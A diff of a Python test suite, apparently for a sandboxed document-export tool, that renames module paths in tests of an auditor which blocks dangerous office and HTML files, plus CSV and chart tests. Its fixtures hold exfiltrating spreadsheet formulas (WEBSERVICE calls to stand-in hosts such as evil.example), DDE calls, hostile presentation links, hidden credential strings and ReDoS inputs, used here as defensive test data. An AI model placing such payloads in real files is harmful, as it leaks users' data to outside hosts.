-    err_single = srv_mod._audit_exported_archive(single_tag_ns, True)
+    err_single = archive_audit._audit_exported_archive(single_tag_ns, True)
     assert err_single is not None and "namespace" in err_single.lower()
 
     ct_ns_buf = io.BytesIO()
@@ -2836,7 +2872,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             f'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">{ct_rows}</Types>',
         )
         zf.writestr("xl/workbook.xml", f'<workbook xmlns="{ss_ns}"/>')
-    assert srv_mod._audit_exported_archive(ct_ns_buf.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(ct_ns_buf.getvalue(), True) is not None
 
     for decoy_frag in (
         '<calcext:color-scale-entry calcext:type="formula" calcext:value="WEBSERVICE(&quot;http://x.y/&quot;&amp;[.A1])" x:type="number"/>',
@@ -2857,7 +2893,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
                 'xmlns:x="urn:decoy:1.0">'
                 f"<office:body><office:spreadsheet>{decoy_frag}</office:spreadsheet></office:body></office:document-content>",
             )
-        assert srv_mod._audit_exported_archive(ob.getvalue(), True) is not None, (
+        assert archive_audit._audit_exported_archive(ob.getvalue(), True) is not None, (
             f"ODF decoy bypassed: {decoy_frag}"
         )
 
@@ -2876,7 +2912,9 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
                 "xl/worksheets/sheet1.xml",
                 f'<worksheet xmlns="{ss_ns}"><conditionalFormatting sqref="A1"><cfRule type="colorScale"><colorScale>{bad_cfvo}</colorScale></cfRule></conditionalFormatting></worksheet>',
             )
-        assert srv_mod._audit_exported_archive(xb.getvalue(), True) is not None, f"cfvo bypassed: {bad_cfvo}"
+        assert archive_audit._audit_exported_archive(xb.getvalue(), True) is not None, (
+            f"cfvo bypassed: {bad_cfvo}"
+        )
 
     good_cfvo_buf = io.BytesIO()
     with zipfile.ZipFile(good_cfvo_buf, "w") as zf:
@@ -2890,7 +2928,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<cfvo type="min"/><cfvo type="percentile" val="50"/><cfvo type="num" val="-12.5"/><cfvo type="max"/>'
             "</colorScale></cfRule></conditionalFormatting></worksheet>",
         )
-    assert srv_mod._audit_exported_archive(good_cfvo_buf.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(good_cfvo_buf.getvalue(), True) is None
 
     good_piv = io.BytesIO()
     with zipfile.ZipFile(good_piv, "w") as zf:
@@ -2910,7 +2948,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<cacheField name="M" formula="\'Unit Price\'*Qty"/>'
             "</cacheFields></pivotCacheDefinition>",
         )
-    assert srv_mod._audit_exported_archive(good_piv.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(good_piv.getvalue(), True) is None
 
     bad_piv = io.BytesIO()
     with zipfile.ZipFile(bad_piv, "w") as zf:
@@ -2924,25 +2962,25 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<cacheField name="WEBSERVICE"/><cacheField name="Bad" formula="\'WEBSERVICE\'(&quot;http://x/&quot;)"/>'
             "</cacheFields></pivotCacheDefinition>",
         )
-    assert srv_mod._audit_exported_archive(bad_piv.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(bad_piv.getvalue(), True) is not None
 
     for blob in (b"<!---->" * 570_000, b"<?a?>" * 800_000):
         t0 = time.monotonic()
-        assert srv_mod._scan_payload(blob) is None
+        assert zip_xml._scan_payload(blob) is None
         assert (time.monotonic() - t0) < 2.5, f"quadratic slowdown on {blob[:10]!r}"
     t0 = time.monotonic()
-    gs = office._SafeXmlGuardStream(io.BytesIO(b"<root>" + b"<!---->" * 250_000 + b"</root>"))
+    gs = xml_guard._SafeXmlGuardStream(io.BytesIO(b"<root>" + b"<!---->" * 250_000 + b"</root>"))
     while gs.read(65_536):
         pass
     assert (time.monotonic() - t0) < 2.0
 
-    assert "credential" in (srv_mod._scan_payload(b'AKIAIOSF<b title="x>y<a">ODNN7EXAMPLE" >') or "")
-    assert "credential" in (srv_mod._scan_payload(b"AKIAIOSF<b title='x>y<a'>ODNN7EXAMPLE' >") or "")
+    assert "credential" in (zip_xml._scan_payload(b'AKIAIOSF<b title="x>y<a">ODNN7EXAMPLE" >') or "")
+    assert "credential" in (zip_xml._scan_payload(b"AKIAIOSF<b title='x>y<a'>ODNN7EXAMPLE' >") or "")
 
     key = "AKIAIOSFODNN7EXAMPLE"
     encoded_key = "".join(f"&#{'0' * 450}{ord(c)};" for c in key).encode("ascii")
     padded_secret = (b"x" * (262_144 - len(encoded_key) // 2)) + encoded_key + (b"y" * 1024)
-    assert "credential" in (srv_mod._scan_payload(padded_secret) or "")
+    assert "credential" in (zip_xml._scan_payload(padded_secret) or "")
 
     fods_long_comment = (
         b"<?xml version='1.0' encoding='UTF-8'?>"
@@ -2963,7 +3001,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
         )
         zf.writestr("xl/workbook.xml", f'<workbook xmlns="{ss_ns}"/>')
         zf.writestr("xl/customXml/item1.xml", fods_long_comment)
-    assert srv_mod._audit_exported_archive(oo_with_fods.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(oo_with_fods.getvalue(), True) is not None
 
     odp_nav = io.BytesIO()
     with zipfile.ZipFile(odp_nav, "w") as zf:
@@ -2983,7 +3021,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<presentation:event-listener script:event-name="dom:click" presentation:action="last-visited-page"/>'
             "</office:presentation></office:body></office:document-content>",
         )
-    assert srv_mod._audit_exported_archive(odp_nav.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(odp_nav.getvalue(), True) is None
     odp_evil = io.BytesIO()
     with zipfile.ZipFile(odp_evil, "w") as zf:
         zf.writestr("mimetype", "application/vnd.oasis.opendocument.presentation")
@@ -3000,7 +3038,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<presentation:event-listener presentation:action="show" xlink:href="http://evil/x"/>'
             "</office:presentation></office:body></office:document-content>",
         )
-    assert srv_mod._audit_exported_archive(odp_evil.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(odp_evil.getvalue(), True) is not None
 
     odt_vars = io.BytesIO()
     with zipfile.ZipFile(odt_vars, "w") as zf:
@@ -3018,7 +3056,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
             '<text:variable-set text:name="Co" text:formula="ooow:&quot;Acme&quot;">Acme</text:variable-set></text:p>'
             "</office:text></office:body></office:document-content>",
         )
-    assert srv_mod._audit_exported_archive(odt_vars.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(odt_vars.getvalue(), True) is None
 
     csv_f = tmp_path / "a.csv"
     csv_f.write_text("k,v\n1,2\n")
@@ -3026,14 +3064,14 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
         bsdtar_zip = subprocess.check_output(
             ["bsdtar", "--format", "zip", "-cf", "-", "-C", str(tmp_path), "a.csv"]
         )
-        assert office.find_zip_eocd(bsdtar_zip) is not None
-        assert srv_mod._scan_payload(bsdtar_zip) is None
-        assert srv_mod._audit_exported_archive(bsdtar_zip, False) is None
+        assert end_record.find_zip_eocd(bsdtar_zip) is not None
+        assert zip_xml._scan_payload(bsdtar_zip) is None
+        assert archive_audit._audit_exported_archive(bsdtar_zip, False) is None
     plain_z = io.BytesIO()
     with zipfile.ZipFile(plain_z, "w") as zf:
         zf.writestr("a.csv", "k,v\n1,2\n")
-    assert office.find_zip_eocd(plain_z.getvalue() + b"\x00" * 100) is not None
-    assert office.find_zip_eocd(plain_z.getvalue() + b"\x00" * 100 + b"X") is None
+    assert end_record.find_zip_eocd(plain_z.getvalue() + b"\x00" * 100) is not None
+    assert end_record.find_zip_eocd(plain_z.getvalue() + b"\x00" * 100 + b"X") is None
 
 
 async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
@@ -3060,8 +3098,11 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
     from types import SimpleNamespace
     from xml.sax.saxutils import quoteattr
 
-    from sandbox_mcp import office
     from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import cancelling, text_scanner, xml_text
+    from sandbox_mcp.export_checks import limits as server_limits
+    from sandbox_mcp.office.audit import flat_odf, ods_conditions, ods_formulas, xlsx_parts, xml_guard
+    from sandbox_mcp.office.audit import limits as office_limits
 
     files: dict[str, bytes] = {}
 
@@ -3192,7 +3233,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         return value + extra, ctx_var.get()
 
     for _ in range(3):
-        assert await srv_mod._run_in_fresh_thread(_probe, 1, extra=2) == (3, "copied")
+        assert await cancelling._run_in_fresh_thread(_probe, 1, extra=2) == (3, "copied")
         assert not workers[-1].is_alive()
     assert len({id(t) for t in workers}) == 3
     assert all(t.daemon and t is not threading.main_thread() for t in workers)
@@ -3201,9 +3242,9 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         raise exc
 
     with pytest.raises(ValueError, match="boom"):
-        await srv_mod._run_in_fresh_thread(_raise, ValueError("boom"))
+        await cancelling._run_in_fresh_thread(_raise, ValueError("boom"))
     with pytest.raises(RuntimeError):
-        await srv_mod._run_in_fresh_thread(_raise, StopIteration())
+        await cancelling._run_in_fresh_thread(_raise, StopIteration())
 
     started, gate = threading.Event(), threading.Event()
 
@@ -3212,7 +3253,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         gate.wait(10)
         return "done"
 
-    audit = asyncio.ensure_future(srv_mod._run_in_fresh_thread(_wait_for_gate))
+    audit = asyncio.ensure_future(cancelling._run_in_fresh_thread(_wait_for_gate))
     released: list[bool] = []
     audit.add_done_callback(lambda _f: released.append(True))
     outer = asyncio.ensure_future(asyncio.wait_for(asyncio.shield(audit), 0.05))
@@ -3227,17 +3268,17 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
     async def _no_pool(*_a, **_kw):
         raise AssertionError("audits must not run on pooled threads")
 
-    monkeypatch.setattr(srv_mod.asyncio, "to_thread", _no_pool)
+    monkeypatch.setattr(cancelling.asyncio, "to_thread", _no_pool)
     assert await _export("ok.xlsx", _xlsx(f'<worksheet xmlns="{ss_ns}"/>')) is None
     assert await _snapshot({"./a.csv": b"a,b\n1,2\n"}) is None
 
-    many_pis = "".join(f"<?p{i}?>" for i in range(office._MAX_XML_PIS + 1))
+    many_pis = "".join(f"<?p{i}?>" for i in range(xml_guard._MAX_XML_PIS + 1))
     assert "processing instructions" in (await _export("pi.xlsx", _xlsx(f"<r>{many_pis}</r>")) or "")
     assert (
         await _export("pi_ok.xlsx", _xlsx('<?mso-application progid="Excel.Sheet"?>' + "<?p?>" * 50 + "<r/>"))
         is None
     )
-    long_name = "t" * (office._MAX_XML_NAME_LEN + 1)
+    long_name = "t" * (xml_guard._MAX_XML_NAME_LEN + 1)
     for bad_xml in (f"<r><{long_name}/></r>", f'<r {long_name}="1"/>', f'<x:{long_name} xmlns:x="urn:x"/>'):
         assert "oversized XML name" in (await _export("name.xlsx", _xlsx(bad_xml)) or "")
         for part in ("[Content_Types].xml", "_rels/.rels"):
@@ -3247,27 +3288,27 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
                 part: bad_xml,
             }
             assert "oversized XML name" in (await _export("name.xlsx", _zip(pkg)) or ""), part
-    assert await _export("name_ok.xlsx", _xlsx(f"<r><{'t' * office._MAX_XML_NAME_LEN}/></r>")) is None
+    assert await _export("name_ok.xlsx", _xlsx(f"<r><{'t' * xml_guard._MAX_XML_NAME_LEN}/></r>")) is None
 
     def _cond(expr: str) -> bytes:
         return _odf("spreadsheet", f"<table:content-validation table:condition={quoteattr(expr)}/>")
 
     t0 = time.perf_counter()
     for bomb in ("a-" * 62_000, "is-true-formula(" * 7_800):
-        assert office._audit_ods_condition(bomb, safe_names_lower=set()) == "oversized ODF condition"
-    office._audit_ods_condition("a-" * 8_000, safe_names_lower=set())
+        assert ods_conditions._audit_ods_condition(bomb, safe_names_lower=set()) == "oversized ODF condition"
+    ods_conditions._audit_ods_condition("a-" * 8_000, safe_names_lower=set())
     assert "unclosed call" in (
-        office._audit_ods_condition("is-true-formula(" * 1_000, safe_names_lower=set()) or ""
+        ods_conditions._audit_ods_condition("is-true-formula(" * 1_000, safe_names_lower=set()) or ""
     )
-    assert "unclosed" in (office._audit_ods_condition("[" * 16_000, safe_names_lower=set()) or "")
+    assert "unclosed" in (ods_conditions._audit_ods_condition("[" * 16_000, safe_names_lower=set()) or "")
     calls = ("is-true-formula", "formula-is")
-    assert office._extract_balanced_call_bodies("is-true-formula(" * 7_800, calls) is None
+    assert ods_formulas._extract_balanced_call_bodies("is-true-formula(" * 7_800, calls) is None
     nested = "is-true-formula(" * 7_800 + ")" * 7_800
-    assert office._extract_balanced_call_bodies(nested, calls) == [nested[16:-1]]
-    office._audit_ooow_formula("a-" * 8_000)
-    office._audit_smil_anim_formula("a-" * 8_000)
+    assert ods_formulas._extract_balanced_call_bodies(nested, calls) == [nested[16:-1]]
+    ods_formulas._audit_ooow_formula("a-" * 8_000)
+    ods_formulas._audit_smil_anim_formula("a-" * 8_000)
     assert time.perf_counter() - t0 < 0.5
-    assert office._extract_balanced_call_bodies(
+    assert ods_formulas._extract_balanced_call_bodies(
         'is-true-formula(A(")") ) and formula-is([.B1]=")")', calls
     ) == [
         'A(")") ',
@@ -3280,8 +3321,8 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         "is-true-formula(1) and is-true-formula(2",
     ):
         assert await _export("c.ods", _cond(evil)) is not None, evil
-    assert "disallowed function" in (office._audit_ooow_formula("ooow:1-DDE(2)") or "")
-    assert "disallowed function" in (office._audit_smil_anim_formula("1-DDE(2)") or "")
+    assert "disallowed function" in (ods_formulas._audit_ooow_formula("ooow:1-DDE(2)") or "")
+    assert "disallowed function" in (ods_formulas._audit_smil_anim_formula("1-DDE(2)") or "")
     for fine in (
         "of:is-true-formula(SUM([.A1:.B2])>MAX(3;4))",
         "of:cell-content-is-between(1,10)",
@@ -3304,7 +3345,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         )
 
     qty = '<cacheField name="Qty"/>'
-    crowd = "".join(f'<s v="item {i}"/>' for i in range(office._MAX_DEFINED_NAMES + 1_000))
+    crowd = "".join(f'<s v="item {i}"/>' for i in range(office_limits._MAX_DEFINED_NAMES + 1_000))
     years = '<cacheField name="Year"><sharedItems><n v="2024"/><n v="2023.0"/><d v="2024-01-31T00:00:00"/></sharedItems></cacheField>'
     for pivot in (
         _pivot(
@@ -3317,7 +3358,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
     ):
         assert await _export("p.xlsx", pivot) is None
         with zipfile.ZipFile(io.BytesIO(pivot)) as zf:
-            assert office._audit_xlsx_xml_formulas({n: zf.read(n) for n in zf.namelist()}) == []
+            assert xlsx_parts._audit_xlsx_xml_formulas({n: zf.read(n) for n in zf.namelist()}) == []
     for pivot in (
         _pivot(qty, "'Rev [USD]'/Qty"),
         _pivot(f'<cacheField name="WEBSERVICE"/>{qty}', "'WEBSERVICE'(\"http://x\")"),
@@ -3357,9 +3398,9 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
     ):
         assert "credential" in (await _export("x.html", markup.encode()) or ""), markup
         for cut in range(0, len(markup), 7):
-            lead = b"<p>x</p>".ljust(srv_mod._SCAN_CHUNK_BYTES - cut)
+            lead = b"<p>x</p>".ljust(server_limits._SCAN_CHUNK_BYTES - cut)
             assert "credential" in (
-                srv_mod._scan_export_normalized(lead + markup.encode() + b"<p>y</p>") or ""
+                xml_text._scan_export_normalized(lead + markup.encode() + b"<p>y</p>") or ""
             ), (markup, cut)
     benign_html = '<!DOCTYPE html><html><!-- a --><p title=">">AKIA IOSF</p><b a=x">1 < 2</b><!--></html>'
     assert await _export("x.html", benign_html.encode()) is None
@@ -3374,14 +3415,14 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
                 f'?>{left}<i a=">">{right}',
             ):
                 whole = long_token + tail
-                got = srv_mod._IncrementalTextScanner("utf-8")
+                got = text_scanner._IncrementalTextScanner("utf-8")
                 pieces = [got._strip_html(whole[i : i + 65_536]) for i in range(0, len(whole), 65_536)]
-                assert "".join(pieces) == srv_mod._IncrementalTextScanner("utf-8")._strip_html(whole)
+                assert "".join(pieces) == text_scanner._IncrementalTextScanner("utf-8")._strip_html(whole)
                 pieces = [got._strip_xml(whole[i : i + 65_536]) for i in range(0, len(whole), 65_536)]
-                assert "".join(pieces) == srv_mod._IncrementalTextScanner("utf-8")._strip_xml(whole)
+                assert "".join(pieces) == text_scanner._IncrementalTextScanner("utf-8")._strip_xml(whole)
     for flood in (b"<a", b'<a"', b"<!--", b"<?", b'<b a="', b"<<b>", b'</b " >', b"<!---->", b"<b a= "):
         t0 = time.perf_counter()
-        assert srv_mod._scan_export_normalized((flood * (9_000_000 // len(flood) + 1))[:9_000_000]) is None
+        assert xml_text._scan_export_normalized((flood * (9_000_000 // len(flood) + 1))[:9_000_000]) is None
         assert time.perf_counter() - t0 < 5.0, f"non-linear on {flood!r}"
 
     doctype = '<!DOCTYPE manifest:manifest PUBLIC "-//OpenOffice.org//DTD Manifest 1.0//EN" "Manifest.dtd">'
@@ -3417,7 +3458,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
             return super().read(1 if size else 0)
 
     def _drain(raw: str, *, allow: bool) -> None:
-        guard = office._SafeXmlGuardStream(_Dribble(raw.encode()), allow_odf_manifest_doctype=allow)
+        guard = xml_guard._SafeXmlGuardStream(_Dribble(raw.encode()), allow_odf_manifest_doctype=allow)
         while guard.read(65_536):
             pass
 
@@ -3482,8 +3523,8 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         for enc in ("utf-8", "utf-16"):
             for doc, blocked in ((evil_doc, True), (good_doc, False)):
                 raw_doc = (prolog + doc).encode(enc)
-                assert office.looks_like_flat_odf_bytes(raw_doc)
-                assert office.stream_looks_like_flat_odf(raw_doc[:7], io.BytesIO(raw_doc[7:]))
+                assert flat_odf.looks_like_flat_odf_bytes(raw_doc)
+                assert flat_odf.stream_looks_like_flat_odf(raw_doc[:7], io.BytesIO(raw_doc[7:]))
                 for name, data in (
                     ("f.xml", raw_doc),
                     ("f.zip", _zip({"a.xml": raw_doc})),
@@ -3508,7 +3549,7 @@ async def test_v12_audit_fresh_thread_redos_pivot_tags_manifest_and_flat_odf(
         b"<!--" + b"x" * 9_000_000,
         b"<document/>",
     ):
-        assert not office.looks_like_flat_odf_bytes(other)
+        assert not flat_odf.looks_like_flat_odf_bytes(other)
     assert time.perf_counter() - t0 < 2.0
     assert await _export("n.xml.gz", gzip.compress(prologs[0].encode() + b"<root/>")) is None
 
@@ -3520,7 +3561,7 @@ def test_v13_audit_ods_condition_named_range_deferred() -> None:
     import io
     import zipfile
 
-    from sandbox_mcp import office
+    from sandbox_mcp.office.audit import archives
 
     def _make_ods(
         *,
@@ -3574,38 +3615,40 @@ def test_v13_audit_ods_condition_named_range_deferred() -> None:
         return buf.getvalue()
 
     assert (
-        office.audit_ooxml_zip_stream(
+        archives.audit_ooxml_zip_stream(
             _make_ods(validation_cond="of:is-true-formula([.A1]&gt;TaxRate)"), expect_ooxml=True
         )
         is None
     )
     assert (
-        office.audit_ooxml_zip_stream(_make_ods(cf_val="formula-is([.A1]&gt;TaxRate)"), expect_ooxml=True)
+        archives.audit_ooxml_zip_stream(_make_ods(cf_val="formula-is([.A1]&gt;TaxRate)"), expect_ooxml=True)
         is None
     )
     assert (
-        office.audit_ooxml_zip_stream(_make_ods(map_cond="formula-is([.A1]&gt;TaxRate)"), expect_ooxml=True)
+        archives.audit_ooxml_zip_stream(_make_ods(map_cond="formula-is([.A1]&gt;TaxRate)"), expect_ooxml=True)
         is None
     )
     assert (
-        office.audit_ooxml_zip_stream(
+        archives.audit_ooxml_zip_stream(
             _make_ods(validation_cond="of:is-true-formula([.A1]&gt;NoSuchName)"), expect_ooxml=True
         )
         is not None
     )
     assert (
-        office.audit_ooxml_zip_stream(_make_ods(cf_val="formula-is([.A1]&gt;NoSuchName)"), expect_ooxml=True)
+        archives.audit_ooxml_zip_stream(
+            _make_ods(cf_val="formula-is([.A1]&gt;NoSuchName)"), expect_ooxml=True
+        )
         is not None
     )
     assert (
-        office.audit_ooxml_zip_stream(
+        archives.audit_ooxml_zip_stream(
             _make_ods(validation_cond='of:is-true-formula(WEBSERVICE("http://evil.example")&gt;TaxRate)'),
             expect_ooxml=True,
         )
         is not None
     )
     assert (
-        office.audit_ooxml_zip_stream(
+        archives.audit_ooxml_zip_stream(
             _make_ods(
                 validation_cond="of:is-true-formula([.A1]&gt;BadExpr)",
                 named_ranges_xml='<table:named-expressions><table:named-expression table:name="BadExpr" table:expression="of:=WEBSERVICE(&quot;http://evil.example&quot;)"/></table:named-expressions>',
@@ -3621,20 +3664,23 @@ def test_load_table_splits_a_csv_saved_with_semicolons_at_its_semicolons(tmp_pat
     eu.write_bytes(
         b'\xef\xbb\xbfName;Amount;Rate;Units;Due\r\nAcme;1.250,50;4,5;1.250;31.12.2025\r\n"Beta; Co";300;5;2.000;01.02.2026\r\n'
     )
-    df = ch.load_table(str(eu))
+    df = csv_files.load_table(str(eu))
     assert list(df.columns) == ["Name", "Amount", "Rate", "Units", "Due"]
     assert df["Name"].tolist() == ["Acme", "Beta; Co"]
     assert df["Amount"].tolist() == ["1.250,50", "300"]
     assert df["Rate"].tolist() == [4.5, 5.0]
     assert df["Units"].tolist() == ["1.250", "2.000"]
     assert df["Due"].tolist() == ["31.12.2025", "01.02.2026"]
-    ch.inspect_files(str(eu))
+    csv_files.inspect_files(str(eu))
     assert "2x5" in capsys.readouterr().out
-    assert ch.load_table(str(eu), sep=";", thousands=".", decimal=",")["Amount"].tolist() == [1250.5, 300]
+    assert csv_files.load_table(str(eu), sep=";", thousands=".", decimal=",")["Amount"].tolist() == [
+        1250.5,
+        300,
+    ]
 
     dots = tmp_path / "dots.csv"
     dots.write_text("Name;Rate;Amount\nAcme;4.5;1,250\nBeta;5.25;2,000\n", encoding="utf-8")
-    df = ch.load_table(str(dots))
+    df = csv_files.load_table(str(dots))
     assert df["Rate"].tolist() == [4.5, 5.25] and df["Amount"].tolist() == ["1,250", "2,000"]
 
 
@@ -3651,7 +3697,7 @@ def test_load_table_splits_a_csv_saved_with_semicolons_at_its_semicolons(tmp_pat
 def test_load_table_reads_other_csvs_at_their_commas(tmp_path, text, columns, first):
     path = tmp_path / "plain.csv"
     path.write_text(text, encoding="utf-8")
-    df = ch.load_table(str(path))
+    df = csv_files.load_table(str(path))
     assert list(df.columns) == columns and df.iloc[0].tolist() == first
 
 
@@ -3703,24 +3749,28 @@ def test_waterfalls_draw_only_real_totals_from_zero(
     values: list[float],
     bars: list[tuple[float, float]],
 ) -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     chart = {"type": "waterfall", "labels": labels, "series": [{"name": "v", "values": values}]}
     theme = resolve_theme("institutional")
     with monkeypatch.context() as m:
-        assert _drawn_bars(m, lambda: ch.save_waterfall(str(tmp_path / "w.png"), labels, values)) == bars
+        assert (
+            _drawn_bars(m, lambda: waterfall.save_waterfall(str(tmp_path / "w.png"), labels, values)) == bars
+        )
     with monkeypatch.context() as m:
         assert _drawn_bars(m, lambda: _render_chart_png(chart, 5_000_000, 3_000_000, theme)) == bars
 
 
 def test_waterfall_totals_that_are_given_are_kept(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     labels, values, theme = ["Start", "Step", "Result"], [10, 5, 14], resolve_theme("institutional")
     rows = [{"stage": lbl, "val": v} for lbl, v in zip(labels, values, strict=True)]
     rows[-1]["isTotal"] = True
     for draw in (
-        lambda: ch.save_waterfall(str(tmp_path / "w.png"), labels, values, totals=[0, -1]),
+        lambda: waterfall.save_waterfall(str(tmp_path / "w.png"), labels, values, totals=[0, -1]),
         lambda: _render_chart_png(
             {"type": "waterfall", "labels": labels, "values": values, "totals": [0, -1]},
             5_000_000,
@@ -3736,7 +3786,8 @@ def test_waterfall_totals_that_are_given_are_kept(tmp_path: Path, monkeypatch: p
 
 
 def test_a_stacked_deck_chart_keeps_negative_parts_below_zero(monkeypatch: pytest.MonkeyPatch) -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     series = [{"name": n, "values": [v]} for n, v in (("Core", 100), ("NewCo", -30), ("Other", 20))]
     chart = {"type": "stacked_bar", "labels": ["2026"], "series": series}
@@ -3772,7 +3823,7 @@ def test_a_stacked_deck_chart_keeps_negative_parts_below_zero(monkeypatch: pytes
 def test_a_waterfalls_closing_level_may_be_off_the_sum_by_rounding(
     labels: list[str], values: list[float], totals: set[int]
 ) -> None:
-    assert ch.waterfall_totals(labels, values) == totals
+    assert waterfall.waterfall_totals(labels, values) == totals
 
 
 def _chart_drawing(draw, monkeypatch: pytest.MonkeyPatch, method: str) -> list[list[float]]:
@@ -3798,7 +3849,8 @@ def _chart_drawing(draw, monkeypatch: pytest.MonkeyPatch, method: str) -> list[l
 def test_a_deck_chart_leaves_out_missing_values(
     monkeypatch: pytest.MonkeyPatch, kind: str, method: str
 ) -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     values = [4, None, 0, "n/a", "(1,200)", float("nan")]
     chart = {"type": kind, "labels": list("abcdef"), "series": [{"name": "v", "values": values}]}
@@ -3813,7 +3865,8 @@ def test_a_deck_chart_leaves_out_missing_values(
 def test_a_deck_line_has_a_gap_and_a_waterfall_no_bar_for_a_missing_value(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     theme = resolve_theme("institutional")
     line = {"type": "line", "xKey": "y", "data": [{"y": "a"}, {"y": "b", "v": 2}, {"y": "c", "v": 3}]}
@@ -3833,7 +3886,8 @@ def test_a_deck_line_has_a_gap_and_a_waterfall_no_bar_for_a_missing_value(
 
 
 def test_a_chart_without_any_value_is_not_drawn() -> None:
-    from sandbox_mcp.pptx_builder import _render_chart_png, resolve_theme
+    from sandbox_mcp.pptx_builder.charts import _render_chart_png
+    from sandbox_mcp.pptx_builder.theme_choice import resolve_theme
 
     chart = {"type": "bar", "labels": ["a", "b"], "series": [{"name": "v", "values": [None, "n/a"]}]}
     assert _render_chart_png(chart, 5_000_000, 3_000_000, resolve_theme("institutional")) is None
@@ -3863,12 +3917,12 @@ def test_a_chart_without_any_value_is_not_drawn() -> None:
     ],
 )
 def test_only_columns_that_add_up_are_totalled(header: str, values: list[float], adds: bool) -> None:
-    assert ch.adds_up(header, values) is adds
+    assert column_meaning.adds_up(header, values) is adds
 
 
 def test_the_total_row_leaves_out_years_unless_asked(tmp_path: Path) -> None:
     rows = [{"Fund": "A", "Year": 2023, "Commitment": 10.0}, {"Fund": "B", "Year": 2024, "Commitment": 20.0}]
-    rep = ch.ExcelReport("Funds")
+    rep = excel_report.ExcelReport("Funds")
     ws = rep.add_sheet("S")
     hdr, end = rep.add_table(ws, rows, total_row=True)
     assert ws.cell(row=end, column=2).value is None
